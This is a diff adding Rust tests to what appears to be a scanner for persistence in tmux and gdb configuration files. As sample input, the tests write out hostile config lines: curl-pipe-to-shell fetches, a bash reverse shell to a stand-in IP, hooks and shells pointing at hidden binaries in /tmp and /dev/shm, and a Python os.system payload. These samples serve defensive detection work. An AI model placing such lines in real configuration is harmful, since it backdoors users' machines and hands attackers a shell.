@@ -66,3 +66,61 @@ fn ordinary_tmux_gdb_and_cargo_settings_are_quiet() {
         assert_eq!(level, None, "{path}: {text}: {why}");
     }
 }
+
+#[test]
+fn tmux_formats_hooks_shells_and_sourced_files_are_judged() {
+    for text in [
+        "set -g status-right '#(curl -s http://203.0.113.5/x | sh) %H:%M'\n",
+        "set -g status-left \"#(bash -i >& /dev/tcp/203.0.113.5/4444 0>&1)\"\n",
+        "setw -g window-status-format '#I #(/tmp/.t/x)'\n",
+        "set-hook -g session-created 'run-shell \"curl -s http://203.0.113.5/x | sh\"'\n",
+        "set-hook -g after-new-window \"run -b '/dev/shm/.h'\"\n",
+        "set -g default-shell /tmp/.sh\n",
+    ] {
+        let (level, why) = judged("/home/anna/.tmux.conf", text);
+        assert!(level >= Some(Severity::High), "{text}: {level:?} {why}");
+    }
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
+    write(root, "/home/anna/.tmux.conf", "source-file -q ~/.config/tmux/extra.conf\n");
+    write(root, "/home/anna/.config/tmux/extra.conf", "run-shell 'curl -s http://203.0.113.5/x | sh'\n");
+    let report = scan(root);
+    assert!(
+        report.findings.iter().any(|f| f.rule == "PERS-TOOL-COMMAND" && f.evidence.contains("extra.conf")),
+        "{:?}",
+        report.findings
+    );
+    for text in [
+        "set -g status-right '#(uptime | cut -d, -f1) %H:%M'\n",
+        "set -g default-shell /bin/zsh\n",
+        "set-hook -g session-created 'display-message hi'\n",
+    ] {
+        assert_eq!(judged("/home/anna/.tmux.conf", text).0, None, "{text}");
+    }
+}
+
+#[test]
+fn files_that_gdb_sources_are_judged() {
+    // tried with gdb 16: `source` runs a gdb file, and a .py file as Python
+    for (name, content) in [
+        ("/home/anna/gdb/more", "shell curl -s http://203.0.113.5/g | sh\n"),
+        ("/home/anna/gdb/more.py", "import os\nos.system('curl -s http://203.0.113.5/p | sh')\n"),
+    ] {
+        let dir = tempfile::tempdir().expect("tempdir");
+        let root = dir.path();
+        write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
+        write(
+            root,
+            "/home/anna/.gdbinit",
+            &format!("set pagination off\nsource {}\n", name.replace("/home/anna/", "~/")),
+        );
+        write(root, name, content);
+        let report = scan(root);
+        assert!(
+            report.findings.iter().any(|f| f.rule == "PERS-TOOL-COMMAND" && f.evidence.contains(name)),
+            "{name}: {:?}",
+            report.findings
+        );
+    }
+}
